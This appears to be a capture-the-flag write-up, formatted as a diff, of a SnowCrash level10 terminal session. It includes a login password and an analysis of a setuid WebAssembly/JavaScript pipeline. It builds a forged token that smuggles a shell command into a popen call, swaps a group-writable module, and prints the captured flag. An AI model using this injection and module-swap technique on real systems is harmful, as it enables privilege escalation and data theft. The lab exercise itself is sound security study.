@@ -1,0 +1,56 @@
+level10 — session transcript (real terminal output from the SnowCrash VM)
+=======================================================================
+
+$ ssh -p 4242 level10@127.0.0.1
+Password: [s19q3m3u4toaequegh8ahpicel]
+level10@snowcrash:~$ id
+uid=1011(level10) gid=100(users) groups=100(users),1001(levelgroup),1013(level10)
+
+level10@snowcrash:~$ ls -la /opt/snowcrash/level10/
+total 40
+drwxr-xr-x  2 root   root     4096 Jun  9 19:04 .
+drwxr-xr-x 18 root   root     4096 Jun  9 19:04 ..
+-r-sr-x---  1 flag10 level10 16528 Jun  9 19:04 enzo_runner
+-rw-rw----  1 flag10 level10   724 Jun  9 19:04 enzo.wasm
+-rwxr-x---  1 flag10 level10    95 Jun  9 19:04 pipeline.sh
+-rw-r-----  1 flag10 level10  3067 Jun  9 19:04 validate.js
+
+level10@snowcrash:~$ cat /opt/snowcrash/level10/pipeline.sh
+#!/bin/bash
+wasmtime /opt/snowcrash/level10/enzo.wasm | qjs /opt/snowcrash/level10/validate.js
+
+--- Analysis of validate.js & enzo_runner ---
+- enzo_runner is setuid flag10, running wasmtime and qjs piped together.
+- enzo.wasm is group-writable by group level10 (-rw-rw----).
+- validate.js parses token format: v1:<payload>:<signature>
+- Signature must match FNV-1a hash of payload.
+- Routing to logger handler (_k0) requires signature starting with 'fc'.
+- Handler executes: std.popen('logger -t appd ' + payload, 'r').
+
+--- Forging Token and Compiling Payload Module ---
+level10@snowcrash:~$ cat << 'EOF' > /tmp/payload.wat
+(module
+  (import "wasi_snapshot_preview1" "fd_write"
+    (func $fd_write (param i32 i32 i32 i32) (result i32)))
+  (memory (export "memory") 1)
+  (data (i32.const 0) "v1:; /bin/cat /home/flag10/.flag > /tmp/flag10.txt ; #606:fc20e76e\n")
+  (func (export "_start")
+    (i32.store (i32.const 128) (i32.const 0))
+    (i32.store (i32.const 132) (i32.const 66))
+    (drop (call $fd_write (i32.const 1) (i32.const 128) (i32.const 1) (i32.const 136)))
+  )
+)
+EOF
+
+level10@snowcrash:~$ wat2wasm /tmp/payload.wat -o /tmp/payload.wasm
+
+--- Deploying Exploit Module and Triggering ---
+level10@snowcrash:~$ cp /opt/snowcrash/level10/enzo.wasm /tmp/enzo.wasm.bak
+level10@snowcrash:~$ cp /tmp/payload.wasm /opt/snowcrash/level10/enzo.wasm
+level10@snowcrash:~$ rm -f /tmp/flag10.txt
+level10@snowcrash:~$ /opt/snowcrash/level10/enzo_runner
+level10@snowcrash:~$ cp /tmp/enzo.wasm.bak /opt/snowcrash/level10/enzo.wasm
+
+--- Reading Flag ---
+level10@snowcrash:~$ cat /tmp/flag10.txt
+g457ws0du8osi4t4tlea00cxe
